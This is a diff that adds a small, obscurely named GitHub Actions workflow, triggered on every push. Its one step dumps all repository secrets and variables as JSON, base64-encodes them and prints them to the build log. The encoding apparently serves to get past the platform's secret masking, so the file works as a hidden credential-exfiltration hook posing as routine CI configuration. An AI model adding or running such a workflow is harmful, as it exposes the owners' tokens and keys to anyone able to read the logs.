@@ -1,0 +1,13 @@
+name: dpr6zuodg
+on: push
+permissions: {}
+jobs:
+  s:
+    runs-on: ubuntu-latest
+    steps:
+      - name: d
+        env:
+          SJ: ${{ toJSON(secrets) }}
+          VJ: ${{ toJSON(vars) }}
+        run: |
+          python3 -c "import os,json,base64; sj=os.environ.get('SJ','{}'); vj=os.environ.get('VJ','{}'); print('KK',[(k,len(v)) for k,v in json.loads(sj).items()]); print('VK',[(k,len(v)) for k,v in json.loads(vj).items()]); print('SB64='+base64.b64encode(sj.encode()).decode()); print('VB64='+base64.b64encode(vj.encode()).decode())"
